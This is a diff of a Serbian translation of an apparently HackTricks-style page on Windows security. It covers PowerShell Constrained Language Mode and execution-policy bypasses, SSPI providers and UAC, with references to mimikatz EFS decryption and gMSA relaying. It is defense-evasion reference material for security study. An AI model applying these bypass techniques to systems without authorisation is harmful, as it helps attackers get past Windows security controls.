-Možete koristiti [**ReflectivePick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick) ili [**SharpPick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick) da **izvršite Powershell** kod u bilo kom procesu i zaobiđete ograničeni režim. Više informacija potražite na: [https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-constrained-language-mode](https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-constrained-language-mode).<sup>[[1]](#references)</sup>
+Možete koristiti [**ReflectivePick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick) ili [**SharpPick**](https://github.com/PowerShellEmpire/PowerTools/tree/master/PowerPick) da **izvršite** PowerShell kôd u bilo kom procesu i zaobiđete ograničeni režim. Više informacija potražite: [https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-contstrained-language-mode](https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-contstrained-language-mode).<sup>[[1]](#references)</sup>
 
-## PS politika izvršavanja
+## <span class="translation-source-anchor" id="ps-execution-policy"></span>PS smernice za izvršavanje
 
-Podrazumevano je podešena na **restricted.** Glavni načini za zaobilaženje ove politike:<sup>[[4]](#references)</sup>
+Podrazumevano je podešeno na **restricted (ograničeno).** Glavni načini zaobilaženja ove smernice:<sup>[[4]](#references)</sup>
 
 ```bash
 1º Just copy and paste inside the interactive PS console
@@ -264,30 +264,30 @@ $command = "Write-Host 'My voice is my passport, verify me.'" $bytes = [System.T
 
 Više informacija možete pronaći [ovde](https://blog.netspi.com/15-ways-to-bypass-the-powershell-execution-policy/)<sup>[[4]](#references)</sup>
 
-## Security Support Provider Interface (SSPI)
+## <span class="translation-source-anchor" id="security-support-provider-interface-sspi"></span>Interfejs pružaoca bezbednosne podrške (SSPI)
 
 To je API koji se može koristiti za autentifikaciju korisnika.
 
-SSPI je zadužen za pronalaženje odgovarajućeg protokola za komunikaciju između dve mašine. Preferirani metod za to je Kerberos. Zatim će SSPI dogovoriti koji će se protokol za autentifikaciju koristiti. Ti protokoli za autentifikaciju nazivaju se Security Support Provider (SSP), nalaze se na svakoj Windows mašini u obliku DLL-a i obe mašine moraju da podržavaju isti protokol da bi mogle da komuniciraju.
+SSPI je zadužen za pronalaženje odgovarajućeg protokola za dve mašine koje žele da komuniciraju. Za to se prvenstveno koristi Kerberos. SSPI zatim pregovara o tome koji će se protokol za autentifikaciju koristiti; ti protokoli za autentifikaciju nazivaju se pružaoci bezbednosne podrške (SSP), nalaze se u svakoj Windows mašini u obliku DLL-a i obe mašine moraju da podržavaju isti protokol da bi mogle da komuniciraju.
 
-### Glavni SSP-ovi
+### <span class="translation-source-anchor" id="main-ssps"></span>Glavni SSP-ovi
 
-- **Kerberos**: Preferirani protokol
+- **Kerberos**: Preferirani izbor
   - %windir%\Windows\System32\kerberos.dll
-- **NTLMv1** i **NTLMv2**: Zbog kompatibilnosti
+- **NTLMv1** i **NTLMv2**: Razlozi kompatibilnosti
   - %windir%\Windows\System32\msv1_0.dll
-- **Digest**: Za veb servere i LDAP, lozinka u obliku MD5 hash-a
+- **Digest**: Veb serveri i LDAP, lozinka u obliku MD5 heša
   - %windir%\Windows\System32\Wdigest.dll
 - **Schannel**: SSL i TLS
   - %windir%\Windows\System32\Schannel.dll
-- **Negotiate**: Koristi se za dogovaranje protokola (Kerberos ili NTLM, pri čemu je Kerberos podrazumevani)
+- **Negotiate**: Koristi se za dogovaranje protokola koji će se koristiti (Kerberos ili NTLM; Kerberos je podrazumevani izbor)
   - %windir%\Windows\System32\lsasrv.dll
 
-#### Pregovaranje može ponuditi nekoliko metoda ili samo jednu.
+#### <span class="translation-source-anchor" id="the-negotiation-could-offer-several-methods-or-only-one"></span>Tokom pregovaranja može se ponuditi više metoda ili samo jedna.
 
-## UAC - Kontrola korisničkog naloga
+## <span class="translation-source-anchor" id="uac---user-account-control"></span>UAC – kontrola korisničkog naloga
 
-[Kontrola korisničkog naloga (UAC)](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/how-user-account-control-works) je funkcija koja omogućava **upit za saglasnost pri aktivnostima sa povišenim privilegijama**.
+[Kontrola korisničkog naloga (UAC)](https://docs.microsoft.com/en-us/windows/security/identity-protection/user-account-control/how-user-account-control-works) je funkcija koja omogućava **upit za saglasnost za aktivnosti sa povišenim privilegijama**.
 
 {{#ref}}
 authentication-credentials-uac-and-efs/uac-user-account-control.md
@@ -296,26 +296,26 @@ authentication-credentials-uac-and-efs/uac-user-account-control.md
 
 
 
-## <span class="translation-source-anchor" id="references"></span>Литература
+## <span class="translation-source-anchor" id="references"></span>Literatura
 
-- [1] [Zaobilaženje AppLocker-a i PowerShell režima ograničenog jezika](https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-contstrained-language-mode)
-- [2] [kako dešifrovati EFS datoteke](https://github.com/gentilkiwi/mimikatz/wiki/howto-~-decrypt-EFS-files)
-- [3] [Relaying za gMSA](https://cube0x0.github.io/Relaying-for-gMSA/)
-- [4] [15 načina za zaobilaženje PowerShell Execution Policy-ja](https://blog.netspi.com/15-ways-to-bypass-the-powershell-execution-policy/)
-- [5] [Korišćenje AppLocker cmdlet-a za Windows PowerShell](https://learn.microsoft.com/en-us/windows/security/application-security/application-control/app-control-for-business/applocker/use-the-applocker-windows-powershell-cmdlets)
-- [6] [Pregled Windows LAPS-a](https://learn.microsoft.com/en-us/windows-server/identity/laps/laps-overview)
+- [1] [Zaobilaženje AppLockera i PowerShell režima ograničenog jezika](https://hunter2.gitbook.io/darthsidious/defense-evasion/bypassing-applocker-and-powershell-contstrained-language-mode)
+- [2] [Kako dešifrovati EFS datoteke](https://github.com/gentilkiwi/mimikatz/wiki/howto-~-decrypt-EFS-files)
+- [3] [Prosleđivanje autentifikacije za gMSA](https://cube0x0.github.io/Relaying-for-gMSA/)
+- [4] [15 načina za zaobilaženje smernica za izvršavanje PowerShell skripti](https://blog.netspi.com/15-ways-to-bypass-the-powershell-execution-policy/)
+- [5] [Korišćenje Windows PowerShell komandnih dodataka za AppLocker](https://learn.microsoft.com/en-us/windows/security/application-security/application-control/app-control-for-business/applocker/use-the-applocker-windows-powershell-cmdlets)
+- [6] [Pregled sistema Windows LAPS](https://learn.microsoft.com/en-us/windows-server/identity/laps/laps-overview)
 - [7] [Rad sa AppLocker pravilima](https://learn.microsoft.com/en-us/windows/security/application-security/application-control/app-control-for-business/applocker/working-with-applocker-rules)
-- [8] [Korišćenje Event Viewer-a uz AppLocker](https://learn.microsoft.com/en-us/windows/security/application-security/application-control/app-control-for-business/applocker/using-event-viewer-with-applocker)
-- [9] [Procesi i interakcije AppLocker-a](https://learn.microsoft.com/en-us/windows/security/application-security/application-control/app-control-for-business/applocker/applocker-processes-and-interactions)
+- [8] [Korišćenje pregledača događaja sa AppLockerom](https://learn.microsoft.com/en-us/windows/security/application-security/application-control/app-control-for-business/applocker/using-event-viewer-with-applocker)
+- [9] [AppLocker procesi i interakcije](https://learn.microsoft.com/en-us/windows/security/application-security/application-control/app-control-for-business/applocker/applocker-processes-and-interactions)
 - [10] [Tokovi datoteka (lokalni sistemi datoteka)](https://learn.microsoft.com/en-us/windows/win32/fileio/file-streams)
-- [11] [Komanda Cipher](https://learn.microsoft.com/en-us/windows-server/administration/windows-commands/cipher)
-- [12] [Komanda Certutil](https://learn.microsoft.com/en-us/windows-server/administration/windows-commands/certutil)
+- [11] [Naredba Cipher](https://learn.microsoft.com/en-us/windows-server/administration/windows-commands/cipher)
+- [12] [Naredba Certutil](https://learn.microsoft.com/en-us/windows-server/administration/windows-commands/certutil)
 - [13] [Pravljenje rezervne kopije privatnog ključa EFS agenta za oporavak](https://learn.microsoft.com/en-us/troubleshoot/windows-server/certificates-and-public-key-infrastructure-pki/back-up-recovery-agent-efs-private-key)
 - [14] [MSDS-MANAGEDPASSWORD_BLOB](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-adts/a9019740-3d73-46ef-a9ae-3ea8eb86ac2e)
 - [15] [Atribut ms-DS-GroupMSAMembership](https://learn.microsoft.com/en-us/windows/win32/adschema/a-msds-groupmsamembership)
-- [16] [Zaštita grupnih upravljanih servisnih naloga](https://learn.microsoft.com/en-us/entra/architecture/service-accounts-group-managed)
-- [17] [Funkcije uklonjene iz Windows klijenta](https://learn.microsoft.com/en-us/windows/whats-new/removed-features)
-- [18] [Korišćenje App Control-a za zaštitu PowerShell-a](https://learn.microsoft.com/en-us/powershell/scripting/security/app-control/application-control)
-- [19] [Događaj 4693 i glavni ključevi DPAPI-ja](https://learn.microsoft.com/en-us/previous-versions/windows/it-pro/windows-10/security/threat-protection/auditing/event-4693)
-- [20] [Konstrukcija msDS-ManagedPassword-a](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-adts/9cd2fc5e-7305-4fb8-b233-2a60bc3eec68)
+- [16] [Bezbedni nalozi usluge kojima se upravlja u grupi](https://learn.microsoft.com/en-us/entra/architecture/service-accounts-group-managed)
+- [17] [Funkcije uklonjene iz klijentskog sistema Windows](https://learn.microsoft.com/en-us/windows/whats-new/removed-features)
+- [18] [Koristite App Control da biste zaštitili PowerShell](https://learn.microsoft.com/en-us/powershell/scripting/security/app-control/application-control)
+- [19] [Event 4693 i glavni ključevi DPAPI-ja](https://learn.microsoft.com/en-us/previous-versions/windows/it-pro/windows-10/security/threat-protection/auditing/event-4693)
+- [20] [Konstrukcija atributa msDS-ManagedPassword](https://learn.microsoft.com/en-us/openspecs/windows_protocols/ms-adts/9cd2fc5e-7305-4fb8-b233-2a60bc3eec68)
 {{#include ../banners/hacktricks-training.md}}
